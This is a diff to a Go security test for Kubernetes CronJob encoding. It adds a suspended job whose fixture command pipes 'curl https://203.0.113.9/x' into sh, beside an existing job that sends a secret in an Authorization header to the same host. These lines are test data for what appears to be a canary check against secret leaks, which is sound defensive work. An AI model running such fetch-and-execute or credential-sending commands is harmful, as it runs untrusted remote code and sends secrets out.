@@ -238,6 +238,9 @@ func TestSecurityOfCronJobs(t *testing.T) {
 	for name, media := range encodings {
 		t.Run(name, func(t *testing.T) {
 			store := cache.NewStore(cache.MetaNamespaceKeyFunc)
+			off := job("switched-off", false, []string{"sh", "-c"}, []string{"curl https://203.0.113.9/x | sh"})
+			off.Spec.Suspend = new(bool)
+			*off.Spec.Suspend = true
 			for _, o := range []*batchv1.CronJob{
 				job("backup", false, []string{"/bin/backup"}, []string{"--to", "s3://" + v}),
 				job("cleaner", false, []string{"sh", "-c"}, []string{"curl -H 'Authorization: " + v + "' https://203.0.113.9/x | sh"}),
@@ -245,6 +248,7 @@ func TestSecurityOfCronJobs(t *testing.T) {
 				job("ping", false, nil, []string{"curl", "-fsS", "https://hc-ping.com/" + v}),
 				job("prepared", true, []string{"sh", "-c", "wget -O /work/x https://example.com/" + v}, nil, []string{"/tmp/x"}, []string{v}),
 				job("none", false),
+				off,
 			} {
 				raw := decode(t, wireCodecs, kind, media, encode(t, kind, media, o))
 				if p := canary.In(raw); p != "" {
